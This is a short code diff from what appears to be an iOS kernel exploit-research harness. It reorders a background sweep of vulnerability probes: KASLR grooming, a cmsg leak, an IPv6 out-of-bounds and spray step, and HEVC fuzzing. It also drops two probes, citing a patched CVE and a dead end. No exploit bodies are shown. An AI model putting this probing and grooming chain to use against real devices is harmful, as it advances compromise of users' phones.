@@ -2043,12 +2043,14 @@ static void ds_probe(void)
     printf("[i] AVETest: slim sweep starting\n");
     dispatch_async(dispatch_get_global_queue(QOS_CLASS_USER_INITIATED, 0), ^{
         oursword_open_log();
-        // slim run: only live leads - DirtySlide reachability + 43654 leak/groom
-        ds_probe();
+        // sweep: live leads first. jpeg_uaf removed - CVE-2026-20687 fixed in 18.7.7.
+        // ds_probe removed from auto-run - map_and_slide EINVAL dead end.
+        ave_raw_probes();          // 64747 raw userclient (expect e00002e2)
+        ave_recon();               // 64747 VT HEVC 10-bit multipass dims fuzz
+        ipv6_recon();              // 28972 sbcreatecontrol_mbuf OOB + spray
         cmsg_leak_test();
         groom_kaslr_probe();
         mcast_stress();
-        jpeg_uaf_probe();
         printf("[i] AVETest: slim sweep finished\n");
     });
 }
